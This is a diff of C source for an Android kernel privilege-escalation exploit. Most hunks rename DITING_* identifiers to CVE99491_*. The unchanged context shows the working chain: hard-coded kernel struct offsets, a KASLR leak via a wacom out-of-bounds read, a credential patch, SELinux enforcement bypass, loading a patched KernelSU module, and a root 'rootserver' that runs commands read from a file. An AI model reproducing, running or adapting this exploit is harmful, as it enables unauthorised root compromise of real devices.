@@ -60,7 +60,7 @@
  * Every target is reached through the direct vals pointer, so the old
  * anchor search and the 24-byte evdev record chain are not needed.
  *
- * Offsets are for the diting 5.10.246 device build (vmlinux .symtab +
+ * Offsets are for the Diting 5.10.246 device build (vmlinux .symtab +
  * disassembly):
  * uhid_device: input_buf@80 (size@84, data@86), waitq@4464,
  *   qlock@4488, head@4492, tail@4493, outq@4496, worker@9216.
@@ -93,32 +93,32 @@
 
 /* --- app-owned runtime directory ---------------------------------------
  * Every mutable path lives inside the private shell-created directory named
- * by DITING_RUN_DIR.  The shared /data/local/tmp directory is never used.
+ * by CVE99491_RUN_DIR.  The shared /data/local/tmp directory is never used.
  */
-#define DITING_RUN_PREFIX "/data/local/tmp/ghostlock-diting-"
-static char g_diting_dir[192];
-static char g_diting_ksu_cfg[512];
-static char g_diting_go_flag[512];
-static char g_diting_child_out[512];
-static char g_diting_exec_out[512];
-static char g_diting_sh_out[512];
-static char g_diting_ksu_out[512];
-static char g_diting_rs_cmd[512];
-static char g_diting_rs_out[512];
-static char g_diting_rs_status[512];
-static char g_diting_rs_log[512];
+#define CVE99491_RUN_PREFIX "/data/local/tmp/ghostlock-cve99491-"
+static char g_cve99491_dir[192];
+static char g_cve99491_ksu_cfg[512];
+static char g_cve99491_go_flag[512];
+static char g_cve99491_child_out[512];
+static char g_cve99491_exec_out[512];
+static char g_cve99491_sh_out[512];
+static char g_cve99491_ksu_out[512];
+static char g_cve99491_rs_cmd[512];
+static char g_cve99491_rs_out[512];
+static char g_cve99491_rs_status[512];
+static char g_cve99491_rs_log[512];
 
-static int diting_make_path(char *out, size_t cap, const char *name)
+static int cve99491_make_path(char *out, size_t cap, const char *name)
 {
-    int n = snprintf(out, cap, "%s/%s", g_diting_dir, name);
+    int n = snprintf(out, cap, "%s/%s", g_cve99491_dir, name);
 
     return (n < 0 || (size_t)n >= cap) ? -1 : 0;
 }
 
-static int diting_init_paths(void)
+static int cve99491_init_paths(void)
 {
-    const char *dir = getenv("DITING_RUN_DIR");
-    const char *prefix = DITING_RUN_PREFIX;
+    const char *dir = getenv("CVE99491_RUN_DIR");
+    const char *prefix = CVE99491_RUN_PREFIX;
     size_t pre = strlen(prefix);
     size_t len;
     struct stat st;
@@ -126,7 +126,7 @@ static int diting_init_paths(void)
     if (!dir || strncmp(dir, prefix, pre) != 0)
         return -1;
     len = strlen(dir);
-    if (len <= pre || len >= sizeof(g_diting_dir) - 64)
+    if (len <= pre || len >= sizeof(g_cve99491_dir) - 64)
         return -1;
     for (const char *p = dir + pre; *p; p++) {
         unsigned char c = (unsigned char)*p;
@@ -138,26 +138,26 @@ static int diting_init_paths(void)
     if (lstat(dir, &st) != 0 || !S_ISDIR(st.st_mode) ||
         st.st_uid != getuid() || (st.st_mode & 0777) != 0711)
         return -1;
-    memcpy(g_diting_dir, dir, len + 1);
-    if (diting_make_path(g_diting_ksu_cfg, sizeof(g_diting_ksu_cfg),
+    memcpy(g_cve99491_dir, dir, len + 1);
+    if (cve99491_make_path(g_cve99491_ksu_cfg, sizeof(g_cve99491_ksu_cfg),
                          "ksu.cfg") != 0 ||
-        diting_make_path(g_diting_go_flag, sizeof(g_diting_go_flag),
+        cve99491_make_path(g_cve99491_go_flag, sizeof(g_cve99491_go_flag),
                          "go.flag") != 0 ||
-        diting_make_path(g_diting_child_out, sizeof(g_diting_child_out),
+        cve99491_make_path(g_cve99491_child_out, sizeof(g_cve99491_child_out),
                          "child.out") != 0 ||
-        diting_make_path(g_diting_exec_out, sizeof(g_diting_exec_out),
+        cve99491_make_path(g_cve99491_exec_out, sizeof(g_cve99491_exec_out),
                          "exec.out") != 0 ||
-        diting_make_path(g_diting_sh_out, sizeof(g_diting_sh_out),
+        cve99491_make_path(g_cve99491_sh_out, sizeof(g_cve99491_sh_out),
                          "sh.out") != 0 ||
-        diting_make_path(g_diting_ksu_out, sizeof(g_diting_ksu_out),
+        cve99491_make_path(g_cve99491_ksu_out, sizeof(g_cve99491_ksu_out),
                          "ksu.out") != 0 ||
-        diting_make_path(g_diting_rs_cmd, sizeof(g_diting_rs_cmd),
+        cve99491_make_path(g_cve99491_rs_cmd, sizeof(g_cve99491_rs_cmd),
                          "cmd") != 0 ||
-        diting_make_path(g_diting_rs_out, sizeof(g_diting_rs_out),
+        cve99491_make_path(g_cve99491_rs_out, sizeof(g_cve99491_rs_out),
                          "cmd.out") != 0 ||
-        diting_make_path(g_diting_rs_status, sizeof(g_diting_rs_status),
+        cve99491_make_path(g_cve99491_rs_status, sizeof(g_cve99491_rs_status),
                          "cmd.status") != 0 ||
-        diting_make_path(g_diting_rs_log, sizeof(g_diting_rs_log),
+        cve99491_make_path(g_cve99491_rs_log, sizeof(g_cve99491_rs_log),
                          "srv.log") != 0)
         return -1;
     return 0;
@@ -1997,14 +1997,14 @@ static void unlink_warn(const char *path) {
 static void ksu_child_stage(void) {
     char cb[1024], mode[16] = "", syms[512] = "", ksm[16] = "";
     unsigned long long slide = 0;
-    int cf = open(g_diting_ksu_cfg, O_RDONLY | O_NOFOLLOW | O_CLOEXEC);
+    int cf = open(g_cve99491_ksu_cfg, O_RDONLY | O_NOFOLLOW | O_CLOEXEC);
     int n, rc, consumed = 0;
 
     if (cf < 0)
         return;
     n = (int)read(cf, cb, sizeof(cb) - 1);
     close(cf);
-    if (unlink(g_diting_ksu_cfg) != 0 && errno != ENOENT)
+    if (unlink(g_cve99491_ksu_cfg) != 0 && errno != ENOENT)
         fprintf(stderr, "[-] child: unlink ksu.cfg errno=%d\n",
                 errno);
     if (n <= 0)
@@ -2096,7 +2096,7 @@ static void rs_clear_cmd(int fd) {
     if (fd >= 0 && ftruncate(fd, 0) == 0)
         return;
     {
-        int f = open(g_diting_rs_cmd, O_WRONLY | O_TRUNC | O_NOFOLLOW | O_CLOEXEC);
+        int f = open(g_cve99491_rs_cmd, O_WRONLY | O_TRUNC | O_NOFOLLOW | O_CLOEXEC);
 
         if (f >= 0)
             close(f);
@@ -2296,7 +2296,7 @@ static void rs_exec(char *line) {
     {
         /* Clear the previous status in place so the client's wait cannot
          * see a stale rc. */
-        int sf0 = rs_open_write(g_diting_rs_status);
+        int sf0 = rs_open_write(g_cve99491_rs_status);
 
         if (sf0 >= 0)
             close(sf0);
@@ -2305,7 +2305,7 @@ static void rs_exec(char *line) {
         pid_t pid = fork();
 
         if (pid == 0) {
-            int of = rs_open_write(g_diting_rs_out);
+            int of = rs_open_write(g_cve99491_rs_out);
             int oe = errno;
 
             rs_log("exec child open out rc=%d errno=%d\n", of, oe);
@@ -2345,7 +2345,7 @@ static void rs_exec(char *line) {
             rs_log("exec child pid=%d rc=%#x\n", (int)pid, st);
             printf("SRV exec rc=%#x\n", st);
             {
-                int sf = rs_open_write(g_diting_rs_status);
+                int sf = rs_open_write(g_cve99491_rs_status);
                 int se = errno;
 
                 rs_log("exec open status rc=%d errno=%d\n", sf, se);
@@ -2362,7 +2362,7 @@ static void rs_exec(char *line) {
             int sf;
 
             rs_log("exec fork failed errno=%d\n", ef);
-            sf = rs_open_write(g_diting_rs_status);
+            sf = rs_open_write(g_cve99491_rs_status);
             if (sf >= 0) {
                 char b[64];
                 int n = snprintf(b, sizeof b, "rc=%d errno=%d\n", -1, ef);
@@ -2383,10 +2383,10 @@ static int rootserver_main(void) {
     setvbuf(stdout, NULL, _IONBF, 0);
     /* run.sh pre-creates this 0666; the O_CREAT fallback is only for the
      * standalone `exp rootserver` test. */
-    rs_log_fd = open(g_diting_rs_log, O_WRONLY | O_APPEND | O_NOFOLLOW |
+    rs_log_fd = open(g_cve99491_rs_log, O_WRONLY | O_APPEND | O_NOFOLLOW |
                      O_CLOEXEC);
     if (rs_log_fd < 0 && errno != ELOOP)
-        rs_log_fd = open(g_diting_rs_log, O_CREAT | O_WRONLY | O_APPEND |
+        rs_log_fd = open(g_cve99491_rs_log, O_CREAT | O_WRONLY | O_APPEND |
                          O_NOFOLLOW | O_CLOEXEC, 0600);
     if (rs_log_fd >= 0)
         (void)fchmod(rs_log_fd, 0600);
@@ -2396,7 +2396,7 @@ static int rootserver_main(void) {
     printf("SRV start pid=%d uid=%u euid=%u logfd=%d\n", (int)getpid(),
            (unsigned)getuid(), (unsigned)geteuid(), rs_log_fd);
     {
-        int df = open(g_diting_dir, O_RDONLY | O_DIRECTORY | O_NOFOLLOW);
+        int df = open(g_cve99491_dir, O_RDONLY | O_DIRECTORY | O_NOFOLLOW);
         int de = errno;
 
         rs_log("server opendir tmp rc=%d errno=%d\n", df, de);
@@ -2409,16 +2409,16 @@ static int rootserver_main(void) {
      * not grant).  Unlink would also race a command pushed early.  Clear
      * the pre-created files in place instead. */
     {
-        int f = rs_open_write(g_diting_rs_out);
+        int f = rs_open_write(g_cve99491_rs_out);
 
         rs_log("server truncate out rc=%d errno=%d\n", f, errno);
         if (f >= 0)
             close(f);
-        f = rs_open_write(g_diting_rs_status);
+        f = rs_open_write(g_cve99491_rs_status);
         rs_log("server truncate status rc=%d errno=%d\n", f, errno);
         if (f >= 0)
             close(f);
-        f = rs_open_write(g_diting_rs_cmd);
+        f = rs_open_write(g_cve99491_rs_cmd);
         rs_log("server truncate cmd rc=%d errno=%d\n", f, errno);
         if (f >= 0)
             close(f);
@@ -2427,10 +2427,10 @@ static int rootserver_main(void) {
     rs_proof("ROOTSERVER");
     end = time(NULL) + 300;
     while (time(NULL) < end) {
-        int cf = open(g_diting_rs_cmd, O_RDWR | O_NOFOLLOW | O_CLOEXEC);
+        int cf = open(g_cve99491_rs_cmd, O_RDWR | O_NOFOLLOW | O_CLOEXEC);
 
         if (cf < 0 && errno == EACCES)
-            cf = open(g_diting_rs_cmd, O_RDONLY | O_NOFOLLOW | O_CLOEXEC);
+            cf = open(g_cve99491_rs_cmd, O_RDONLY | O_NOFOLLOW | O_CLOEXEC);
         if (cf >= 0) {
             char line[512];
             ssize_t n = read(cf, line, sizeof(line) - 1);
@@ -2487,7 +2487,7 @@ static int rootserver_main(void) {
  * same task (no exec, so the patched CapEff survives). */
 static void child_final_stage(void) {
     {
-        int of = open(g_diting_ksu_out,
+        int of = open(g_cve99491_ksu_out,
                       O_CREAT | O_WRONLY | O_TRUNC |
                       O_NOFOLLOW | O_CLOEXEC, 0600);
         if (of < 0)
@@ -2503,7 +2503,7 @@ static void child_final_stage(void) {
     setvbuf(stdout, NULL, _IONBF, 0);
     printf("CHILD_FINAL pid=%d uid=%u\n", (int)getpid(),
            (unsigned)getuid());
-#ifndef DITING_NO_KSU
+#ifndef CVE99491_NO_KSU
     ksu_child_stage();
 #endif
     /* Diagnostic: fork + exec one system binary with init-owned fds;
@@ -2512,7 +2512,7 @@ static void child_final_stage(void) {
     {
         pid_t p = fork();
         if (p == 0) {
-            int of = open(g_diting_exec_out,
+            int of = open(g_cve99491_exec_out,
                           O_CREAT | O_WRONLY | O_TRUNC |
                           O_NOFOLLOW | O_CLOEXEC, 0600);
             if (of < 0) {
@@ -2545,7 +2545,7 @@ static void child_final_stage(void) {
     }
     /* In-process proof: this task now runs with the patched credential. */
     {
-        int pf = open(g_diting_child_out,
+        int pf = open(g_cve99491_child_out,
                       O_CREAT | O_WRONLY | O_TRUNC |
                       O_NOFOLLOW | O_CLOEXEC, 0600);
         if (pf < 0)
@@ -2607,7 +2607,7 @@ static void child_final_stage(void) {
      * shell-labelled fds would be denied by the fd-use check after the
      * domain move. */
     {
-        int of = open(g_diting_sh_out,
+        int of = open(g_cve99491_sh_out,
                       O_CREAT | O_WRONLY | O_TRUNC |
                       O_NOFOLLOW | O_CLOEXEC, 0600);
         if (of < 0)
@@ -2683,7 +2683,7 @@ static int wait_child_main(void) {
              * working across the SID move. */
             int got_flag = 0;
             for (int i = 0; i < 1200; i++) {
-                int gf = open(g_diting_go_flag,
+                int gf = open(g_cve99491_go_flag,
                               O_RDONLY | O_NOFOLLOW | O_CLOEXEC);
                 if (gf >= 0) {
                     char gb;
@@ -3031,8 +3031,8 @@ static void usage(const char *p) {
         "  Runs the full EXP chain: wacom OOB KASLR leak, kmem-trace cred\n"
         "  discovery, direct vals[] credential patch, AVC-setenforce grant,\n"
         "  patched kernelsu.ko load, ksud install and GRANT_ROOT.\n"
-        "  Needs DITING_RUN_DIR plus the staged KSU inputs named by\n"
-        "  DITING_SYMS, DITING_KO and DITING_LIBKSUD (--syms overrides).\n",
+        "  Needs CVE99491_RUN_DIR plus the staged KSU inputs named by\n"
+        "  CVE99491_SYMS, CVE99491_KO and CVE99491_LIBKSUD (--syms overrides).\n",
         p);
 }
 
@@ -3119,8 +3119,8 @@ static int parse_cpu_spec(const char *spec, int *mask_out) {
 }
 
 int main(int argc, char **argv) {
-    if (diting_init_paths() != 0) {
-        fprintf(stderr, "[-] DITING_RUN_DIR missing or invalid\n");
+    if (cve99491_init_paths() != 0) {
+        fprintf(stderr, "[-] CVE99491_RUN_DIR missing or invalid\n");
         return 1;
     }
     if (argc > 1 && !strcmp(argv[1], "wait"))
@@ -3342,11 +3342,11 @@ int main(int argc, char **argv) {
         }
     }
 
-#ifndef DITING_NO_KSU
+#ifndef CVE99491_NO_KSU
     if (syms == NULL || !syms[0])
-        syms = getenv("DITING_SYMS");
+        syms = getenv("CVE99491_SYMS");
     if (syms == NULL || syms[0] != '/' || strlen(syms) >= 480) {
-        fprintf(stderr, "[-] missing DITING_SYMS or --syms\n");
+        fprintf(stderr, "[-] missing CVE99491_SYMS or --syms\n");
         return 2;
     }
     {
@@ -3365,12 +3365,12 @@ int main(int argc, char **argv) {
     /* Coordination/proof files are recreated per run inside the private
      * directory; a stale go.flag would let the child leave its wait loop
      * early. */
-    unlink_warn(g_diting_go_flag);
-    unlink_warn(g_diting_ksu_cfg);
-    unlink_warn(g_diting_child_out);
-    unlink_warn(g_diting_exec_out);
-    unlink_warn(g_diting_sh_out);
-    unlink_warn(g_diting_ksu_out);
+    unlink_warn(g_cve99491_go_flag);
+    unlink_warn(g_cve99491_ksu_cfg);
+    unlink_warn(g_cve99491_child_out);
+    unlink_warn(g_cve99491_exec_out);
+    unlink_warn(g_cve99491_sh_out);
+    unlink_warn(g_cve99491_ksu_out);
     /* The final stage runs with fsuid 0 after the credential patch and
      * cannot create files in this 0711 directory (other has x only).
      * Pre-create the logs with owner-only mode so its opens keep working
@@ -3378,10 +3378,10 @@ int main(int argc, char **argv) {
     {
         static const char *logs_g[4];
 
-        logs_g[0] = g_diting_child_out;
-        logs_g[1] = g_diting_exec_out;
-        logs_g[2] = g_diting_sh_out;
-        logs_g[3] = g_diting_ksu_out;
+        logs_g[0] = g_cve99491_child_out;
+        logs_g[1] = g_cve99491_exec_out;
+        logs_g[2] = g_cve99491_sh_out;
+        logs_g[3] = g_cve99491_ksu_out;
         for (unsigned i = 0; i < 4; i++) {
             int lf = open(logs_g[i], O_CREAT | O_WRONLY | O_TRUNC |
                           O_NOFOLLOW | O_CLOEXEC, 0600);
@@ -3676,11 +3676,11 @@ int main(int argc, char **argv) {
         _exit(1);
     }
 
-#ifndef DITING_NO_KSU
+#ifndef CVE99491_NO_KSU
     /* 6. Hand the KSU stage its slide and symbol path; the command pipe
      *    is dead after the domain move, so it is a file. */
     {
-        int kf = open(g_diting_ksu_cfg,
+        int kf = open(g_cve99491_ksu_cfg,
                       O_CREAT | O_WRONLY | O_TRUNC | O_NOFOLLOW | O_CLOEXEC,
                       0666);
         int cfg_bad = 0;
@@ -3737,7 +3737,7 @@ int main(int argc, char **argv) {
     uint64_t avc_pending[8];
     int avc_pending_n = 0;
 
-#ifndef DITING_NO_KSU
+#ifndef CVE99491_NO_KSU
     setenv("KSUD_MODE", ksud_mode ? "late-load" : "finit_module", 1);
     if (ksu_preprepare_module(slide, syms) != 0)
         printf("[-] module pre-patch failed\n");
@@ -4100,7 +4100,7 @@ int main(int argc, char **argv) {
     printf("[*] releasing child (flag-gated)\n");
     (void)!write(go, "X", 1);
     {
-        int gg = open(g_diting_go_flag,
+        int gg = open(g_cve99491_go_flag,
                       O_CREAT | O_WRONLY | O_TRUNC | O_NOFOLLOW |
                       O_CLOEXEC, 0666);
 
@@ -4119,14 +4119,14 @@ int main(int argc, char **argv) {
      *    opens cve99491.sh.out, so give it a larger window. */
     {
         int saw_final = 0;
-#ifdef DITING_NO_KSU
+#ifdef CVE99491_NO_KSU
         long dl = now_ms() + 30000;
 #else
         long dl = now_ms() + 180000;
 #endif
 
         while (now_ms() < dl) {
-            int sf = open(g_diting_sh_out,
+            int sf = open(g_cve99491_sh_out,
                           O_RDONLY | O_NOFOLLOW | O_CLOEXEC);
 
             if (sf >= 0) {
@@ -4142,7 +4142,7 @@ int main(int argc, char **argv) {
             usleep(100000);
         }
         if (saw_final) {
-#ifdef DITING_NO_KSU
+#ifdef CVE99491_NO_KSU
             printf("[*] child final stage finished (ksu disabled)\n");
 #else
             printf("[*] child final stage finished (ksu enabled)\n");
@@ -4163,10 +4163,10 @@ int main(int argc, char **argv) {
     {
         const char *paths[4];
 
-        paths[0] = g_diting_ksu_out;
-        paths[1] = g_diting_child_out;
-        paths[2] = g_diting_exec_out;
-        paths[3] = g_diting_sh_out;
+        paths[0] = g_cve99491_ksu_out;
+        paths[1] = g_cve99491_child_out;
+        paths[2] = g_cve99491_exec_out;
+        paths[3] = g_cve99491_sh_out;
         for (int k = 0; k < 4; k++) {
             int pf = open(paths[k], O_RDONLY);
 
@@ -4185,7 +4185,7 @@ int main(int argc, char **argv) {
             }
             /* Keep proof files for the app to read after exit. */
         }
-        unlink_warn(g_diting_go_flag);
+        unlink_warn(g_cve99491_go_flag);
     }
     {
         int status = 0;
